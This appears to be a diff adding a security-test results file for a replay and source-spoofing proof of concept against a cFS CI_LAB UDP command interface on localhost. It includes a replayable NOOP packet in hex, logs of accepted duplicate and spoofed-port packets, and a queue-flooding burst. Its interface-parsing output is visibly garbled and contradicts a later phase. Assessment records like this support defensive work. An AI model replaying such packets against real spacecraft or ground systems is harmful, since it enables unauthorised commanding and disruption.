@@ -1,0 +1,105 @@
+{
+  "poc_id": "POC-18",
+  "finding_id": "CS-01",
+  "name": "CCSDS Replay Attack + Source Spoofing",
+  "mitre": [
+    "T1499.001",
+    "T1205",
+    "T1565.001"
+  ],
+  "sparta": [
+    "EX-0001.02",
+    "IMP-0002",
+    "REC-0006"
+  ],
+  "started": "2026-05-04T15:10:52.188675",
+  "plugin_issues": [],
+  "missing_security_features": [
+    "HMAC/MAC authentication",
+    "TLS encryption",
+    "Source IP whitelist",
+    "Replay counter enforcement",
+    "SDLS (CCSDS 355.0-B-1)"
+  ],
+  "reference_packet_hex": "1884c00100010000",
+  "reference_packet_apid": "0x1884",
+  "replay_sent": 5,
+  "replay_total": 5,
+  "source_variation_results": [
+    {
+      "src_port": 0,
+      "accepted": true
+    },
+    {
+      "src_port": 9001,
+      "accepted": true
+    },
+    {
+      "src_port": 9002,
+      "accepted": true
+    },
+    {
+      "src_port": 9999,
+      "accepted": true
+    }
+  ],
+  "burst_sent": 20,
+  "burst_rate_pps": 245280.9,
+  "success": true,
+  "log": [
+    "[2026-05-04 15:10:52.188] POC-18 (CS-01) — CCSDS Replay Attack + Source Spoofing",
+    "[2026-05-04 15:10:52.188] Target: 127.0.0.1:1234 (CI_LAB UDP)",
+    "[2026-05-04 15:10:52.188] ============================================================",
+    "[2026-05-04 15:10:52.188] PHASE A — Plugin interface security parameter audit",
+    "[2026-05-04 15:10:52.188] ============================================================",
+    "[2026-05-04 15:10:52.188] [+] Found UDP interface line: INTERFACE <%= cfs_target_name %>_INT udp_interface.rb <%= ip %> <%= port_tc %> <%= port_tm %> nil nil 128 nil nil",
+    "[2026-05-04 15:10:52.188]     [0] host                 = <%=",
+    "[2026-05-04 15:10:52.188]     [1] write_port           = ip",
+    "[2026-05-04 15:10:52.188]     [2] read_port            = %>",
+    "[2026-05-04 15:10:52.188]     [3] write_timeout        = <%=",
+    "[2026-05-04 15:10:52.188]     [4] read_timeout         = port_tc",
+    "[2026-05-04 15:10:52.188]     [5] bind_port            = %>",
+    "[2026-05-04 15:10:52.188]     [6] write_dest_port      = <%=",
+    "[2026-05-04 15:10:52.188]     [7] interface_address    = port_tm",
+    "[2026-05-04 15:10:52.189] [*] No nil timeout parameters found (may not be using UDP interface)",
+    "[2026-05-04 15:10:52.189]   [MISS] HMAC/MAC authentication            : ABSENT — CCSDS secondary header has 1-byte XOR only",
+    "[2026-05-04 15:10:52.189]   [MISS] TLS encryption                     : ABSENT — UDP is always plaintext",
+    "[2026-05-04 15:10:52.189]   [MISS] Source IP whitelist                : ABSENT — CI_LAB OS_SocketRecvFrom does not validate source",
+    "[2026-05-04 15:10:52.189]   [MISS] Replay counter enforcement         : ABSENT — sequence counter not checked by CI_LAB",
+    "[2026-05-04 15:10:52.189]   [MISS] SDLS (CCSDS 355.0-B-1)             : ABSENT — not compiled into cFS build",
+    "[2026-05-04 15:10:52.189] \n============================================================",
+    "[2026-05-04 15:10:52.189] PHASE B — Send reference NOOP packet (capture baseline)",
+    "[2026-05-04 15:10:52.189] ============================================================",
+    "[2026-05-04 15:10:52.189] [+] Sent CI_LAB NOOP (APID=0x1884 CC=0x00): ok=True bytes=8",
+    "[2026-05-04 15:10:52.189]     hex: 1884c00100010000",
+    "[2026-05-04 15:10:52.390] \n============================================================",
+    "[2026-05-04 15:10:52.390] PHASE C — Replay attack: same packet 5×",
+    "[2026-05-04 15:10:52.390] ============================================================",
+    "[2026-05-04 15:10:52.390] [*] Sending IDENTICAL packet (seq_count=1) repeatedly:",
+    "[2026-05-04 15:10:52.390] [*] No nonce / replay window → CI_LAB accepts all",
+    "[2026-05-04 15:10:52.390]   [replay 1/5] sent 8 bytes — seq_count=1 (DUPLICATE)",
+    "[2026-05-04 15:10:52.441]   [replay 2/5] sent 8 bytes — seq_count=1 (DUPLICATE)",
+    "[2026-05-04 15:10:52.492]   [replay 3/5] sent 8 bytes — seq_count=1 (DUPLICATE)",
+    "[2026-05-04 15:10:52.544]   [replay 4/5] sent 8 bytes — seq_count=1 (DUPLICATE)",
+    "[2026-05-04 15:10:52.596]   [replay 5/5] sent 8 bytes — seq_count=1 (DUPLICATE)",
+    "[2026-05-04 15:10:52.647] [+] Replay result: 5/5 accepted (no NACK from CI_LAB)",
+    "[2026-05-04 15:10:52.647] [!] Absence of error = no replay protection confirmed",
+    "[2026-05-04 15:10:52.647] \n============================================================",
+    "[2026-05-04 15:10:52.647] PHASE D — Source variation: send from different local ports",
+    "[2026-05-04 15:10:52.647] ============================================================",
+    "[2026-05-04 15:10:52.647] [*] CI_LAB has no source IP whitelist; accepts from any socket",
+    "[2026-05-04 15:10:52.647]   [+] Sent from src_port=random → accepted",
+    "[2026-05-04 15:10:52.705]   [+] Sent from src_port=9001 → accepted",
+    "[2026-05-04 15:10:52.755]   [+] Sent from src_port=9002 → accepted",
+    "[2026-05-04 15:10:52.808]   [+] Sent from src_port=9999 → accepted",
+    "[2026-05-04 15:10:52.859] [!] All source ports accepted — no IP/port filtering in CI_LAB",
+    "[2026-05-04 15:10:52.859] \n============================================================",
+    "[2026-05-04 15:10:52.859] PHASE E — Nil-timeout stress: burst 20 packets to fill input queue",
+    "[2026-05-04 15:10:52.859] ============================================================",
+    "[2026-05-04 15:10:52.859] [*] CI_LAB_PLATFORM_MAX_INGEST_PKTS = 10 (ci_lab_internal_cfg.h:51)",
+    "[2026-05-04 15:10:52.859] [*] Exceeding queue causes CFE_SB_BUF_ALOC_ERR; nil write_timeout means",
+    "[2026-05-04 15:10:52.859] [*] OpenC3 udp_interface.rb blocks indefinitely on write under load",
+    "[2026-05-04 15:10:52.859] [+] Burst sent: 20/20 in 0.000s  (245281 pkt/s)",
+    "[2026-05-04 15:10:52.859] [*] CI_LAB queue depth = 10; 10 packets likely dropped or caused EVS error"
+  ]
+}
